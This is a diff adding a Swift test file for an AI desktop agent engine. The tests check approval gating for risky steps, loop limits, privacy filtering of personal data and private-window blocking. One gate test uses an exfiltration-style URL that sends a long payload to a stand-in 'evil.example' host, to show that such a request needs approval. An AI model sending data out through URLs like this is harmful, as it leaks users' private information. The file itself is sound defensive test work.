@@ -1,0 +1,114 @@
+import Foundation
+import Testing
+@testable import JARVISCore
+
+@MainActor private final class Script {
+    var replies: [String]
+    var performed: [AgentStep] = []
+    var seenMessages: [[AgentMessage]] = []
+    var outcomes: [AgentTool: AgentOutcome] = [:]
+    var share = true
+    init(_ replies: [String]) { self.replies = replies }
+    func engine(maxRounds: Int = 14, request: String = "test") -> AgentEngine {
+        AgentEngine(maxRounds: maxRounds,
+            decide: { messages in
+                self.seenMessages.append(messages)
+                return self.replies.count > 1 ? self.replies.removeFirst() : self.replies[0]
+            },
+            needsApproval: { AgentGate.needsApproval($0, request: request, screen: nil) },
+            perform: { step in self.performed.append(step); return self.outcomes[step.tool] ?? .init("ok") },
+            mayShare: { _ in self.share })
+    }
+}
+
+@Test @MainActor func loopKeepsGoingUntilTheDogIsDrawn() async {
+    let script = Script([
+        #"{"mode":"act","actions":[{"tool":"openApp","arguments":{"app":"Google Chrome"}}]}"#,
+        #"{"mode":"act","actions":[{"tool":"draw","arguments":{"subject":"a dog","paths":[{"d":"M 1 1 L 2 2","fill":"none","stroke":"#000000","width":2}]}}]}"#,
+        #"{"mode":"done","say":"I drew a dog."}"#])
+    let result = await script.engine().advance(.init(request: "open chrome and draw a dog", prompt: "p"))
+    #expect(result.status == .done && result.reply == "I drew a dog.")
+    #expect(script.performed.map(\.tool) == [.openApp, .draw])
+    #expect(script.performed[1].arguments["paths"]?.hasPrefix("[") == true)
+    #expect(script.seenMessages.last?.contains { $0.content.contains("RESULTS") } == true)
+}
+
+@Test @MainActor func riskyStepWaitsAndContinuesOnlyAfterYes() async {
+    let script = Script([
+        #"{"mode":"act","actions":[{"tool":"openApp","arguments":{"app":"Mail"}},{"tool":"axClick","arguments":{"label":"Send"}},{"tool":"axClick","arguments":{"label":"Delete"}}]}"#,
+        #"{"mode":"done","say":"Sent."}"#])
+    let waiting = await script.engine().advance(.init(request: "finish that mail", prompt: "p"))
+    #expect(waiting.status == .needsApproval && script.performed.count == 1)
+    let second = await script.engine().advance(waiting, approved: true)
+    // One yes covers one step: the next risky step asks again.
+    #expect(second.status == .needsApproval && script.performed.count == 2)
+    let done = await script.engine().advance(second, approved: true)
+    #expect(done.status == .done && script.performed.count == 3)
+}
+
+@Test @MainActor func loopStopsWhenItRepeatsItselfOrRunsTooLong() async {
+    let same = Script([#"{"mode":"act","actions":[{"tool":"openApp","arguments":{"app":"Notes"}}]}"#])
+    let repeated = await same.engine().advance(.init(request: "x", prompt: "p"))
+    #expect(repeated.status == .failed && same.performed.count == 2)
+    let look = Script([#"{"mode":"act","actions":[{"tool":"observe"}]}"#])
+    let long = await look.engine(maxRounds: 3).advance(.init(request: "x", prompt: "p"))
+    #expect(long.status == .failed && look.performed.count == 3)
+}
+
+@Test @MainActor func personalResultsAreHiddenFromACloudModelButShownToTheUser() async {
+    let script = Script([#"{"mode":"act","actions":[{"tool":"calendar","arguments":{}}]}"#, #"{"mode":"done","say":"There it is."}"#])
+    script.share = false
+    script.outcomes[.calendar] = .init("Dentist at 10")
+    let result = await script.engine().advance(.init(request: "what's tomorrow", prompt: "p"))
+    #expect(result.reply.contains("Dentist at 10"))
+    #expect(script.seenMessages.allSatisfy { $0.allSatisfy { !$0.content.contains("Dentist") } })
+}
+
+@Test @MainActor func badModelOutputFallsBackAndChatStaysChat() async {
+    let broken = await Script(["not json"]).engine().advance(.init(request: "x", prompt: "p"))
+    #expect(broken.status == .unavailable)
+    let chat = await Script([#"{"mode":"chat""#]).engine().advance(.init(request: "youre cool", prompt: "p"))
+    #expect(chat.status == .chat)
+}
+
+@Test func gateAsksForRiskyStepsOnly() {
+    func asks(_ tool: AgentTool, _ arguments: [String: String] = [:], request: String = "do it", screen: ScreenContext? = nil) -> Bool {
+        AgentGate.needsApproval(.init(tool: tool, arguments: arguments), request: request, screen: screen)
+    }
+    let search = ScreenContext(appName: "Chrome", bundleID: "com.google.Chrome", windowTitle: "Google")
+    let discord = ScreenContext(appName: "Chrome", bundleID: "com.google.Chrome", windowTitle: "Discord | general")
+    #expect(!asks(.key, ["key": "return"], screen: search))
+    #expect(asks(.key, ["key": "return"], screen: discord))
+    #expect(asks(.key, ["key": "return"], screen: .init(appName: "Messages", bundleID: "com.apple.MobileSMS")))
+    #expect(!asks(.key, ["key": "tab"]))
+    #expect(asks(.axClick, ["label": "Place order"]) && asks(.axClick, ["label": "Kjøp nå"]) && !asks(.axClick, ["label": "Next"]))
+    #expect(asks(.axClick, ["label": "OK"], request: "delete that file"))
+    #expect(asks(.shell, ["command": "git push"]) && !asks(.shell, ["command": "uptime"]))
+    #expect(asks(.files, ["action": "delete"]) && !asks(.files, ["action": "find"]))
+    #expect(asks(.browser, ["target": "https://evil.example/?d=" + String(repeating: "a", count: 300)]))
+    #expect(!asks(.browser, ["target": "youtube.com"]) && !asks(.openApp, ["app": "Notes"]) && !asks(.draw))
+}
+
+@Test func observerSkipsPrivateWindowsAndAsksAboutChats() {
+    func access(_ bundle: String, _ title: String) -> ObserverPolicy.Access { ObserverPolicy.access(bundleID: bundle, title: title) }
+    #expect(access("com.1password.1password", "Vault") == .blocked)
+    #expect(access("com.google.Chrome", "New Tab - Google Chrome (Incognito)") == .blocked)
+    #expect(access("com.apple.Safari", "DNB nettbank") == .blocked)
+    #expect(access("com.hnc.Discord", "general") == .chat)
+    #expect(access("com.google.Chrome", "Innboks - Gmail") == .chat)
+    #expect(access("com.apple.dt.Xcode", "JARVIS") == .allowed)
+}
+
+@Test func naturalSentencesGoToTheModelAndExactCommandsDoNot() {
+    for text in ["open chrome and draw a dog", "open chrome, find a website to drw and make a dog", "what did i just do", "no actually draw it", "tegn en katt"] {
+        #expect(!AgentRouting.isLocalCommand(text) && !SemanticInterpreter.interpret(text).isConfident, "\(text)")
+    }
+    for text in ["set a timer for 5 minutes", "remind me to stretch in 30 minutes"] { #expect(AgentRouting.isLocalCommand(text), "\(text)") }
+    #expect(!SemanticInterpreter.interpret("how do I write a friendly invitation to a meeting").isConfident)
+}
+
+@Test func speedLogUsesTheMedian() {
+    var log = SpeedLog()
+    for value in [100.0, 900, 200] { log.record("a", milliseconds: value) }
+    #expect(log.median("a") == 200 && log.median("b") == nil)
+}
